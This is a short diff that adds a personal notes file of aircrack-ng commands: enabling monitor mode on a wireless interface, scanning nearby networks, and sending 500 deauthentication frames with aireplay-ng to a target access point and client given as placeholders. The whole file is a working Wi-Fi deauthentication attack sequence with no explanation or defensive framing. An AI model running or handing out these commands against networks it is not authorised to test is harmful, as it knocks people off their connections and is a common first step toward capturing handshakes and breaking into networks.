@@ -1,0 +1,7 @@
+wlx98254aed7ded
+
+airmon-ng start wlx98254aed7ded
+
+airodump-ng wlx98254aed7ded
+
+aireplay-ng -0 500 -a (bbsid) -c (client mac) wlx98254aed7ded
